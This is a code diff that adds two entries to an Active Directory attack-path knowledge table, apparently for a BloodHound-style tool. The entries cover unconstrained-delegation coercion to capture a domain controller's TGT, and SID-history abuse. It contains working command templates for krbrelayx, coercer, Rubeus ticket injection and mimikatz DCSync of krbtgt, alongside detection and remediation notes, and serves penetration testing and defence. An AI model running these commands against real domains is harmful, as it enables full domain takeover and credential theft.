@@ -181,6 +181,34 @@ export const EDGE_INTEL = {
     references: ["BloodHound CE Edge: UnconstrainedDelegation"]
   },
 
+  CoerceToTGT: {
+    category: "Delegation",
+    mitre: "T1558 / T1187 (Coerce a DC to an unconstrained-delegation host, capture its TGT)",
+    summary: "The source is trusted for unconstrained delegation. Coercing a domain controller to authenticate to it (PrinterBug, PetitPotam) leaves the DC's forwardable TGT in its memory, which is enough to DCSync the domain.",
+    linuxAbuse: ({ srcSam, dc }) =>
+      `# With control of ${srcSam}: listen with its keys, then coerce the DC\n` +
+      `impacket-krbrelayx -hashes :<${srcSam}_nt>\n` +
+      `coercer coerce -t ${dc} -l <${srcSam}_host> -u '<user>' -p '<pass>'`,
+    windowsAbuse: () =>
+      `Rubeus.exe monitor /interval:5 /nowrap\n# coerce the DC (SpoolSample / PetitPotam), then:\nRubeus.exe ptt /ticket:<dc_tgt>\nlsadump::dcsync /user:krbtgt`,
+    opsec: "Coercion RPC (MS-RPRN / MS-EFSR) from the attacker host, then a DC computer-account TGT forwarded to a non-DC (Event ID 4769 / 4624).",
+    remediation: "Remove unconstrained delegation from non-DC accounts and hosts; add Tier-0 accounts to Protected Users; disable the Print Spooler on DCs.",
+    references: ["BloodHound CE Edge: CoerceToTGT"]
+  },
+
+  HasSIDHistory: {
+    category: "Identity",
+    mitre: "T1134.005 (Access Token Manipulation: SID-History Injection)",
+    summary: "The source carries the target's SID in sIDHistory, so every Kerberos ticket it gets includes that SID and all of its rights.",
+    linuxAbuse: ({ srcSam, dom, dc }) =>
+      `# Authenticate as ${srcSam}; the PAC carries the historical SID\n` +
+      `nxc smb ${dc} -u '${srcSam}' -p '<pass>' -d ${dom}`,
+    windowsAbuse: ({ srcSam }) => `Get-ADUser '${srcSam}' -Properties sIDHistory`,
+    opsec: "Ordinary logons by the source; no special event beyond normal authentication.",
+    remediation: "Clear sIDHistory once a migration is finished and keep SID filtering enabled on trusts.",
+    references: ["BloodHound CE Edge: HasSIDHistory"]
+  },
+
   DCSync: {
     category: "ACL Abuse",
     mitre: "T1003.006 (OS Credential Dumping: DCSync)",
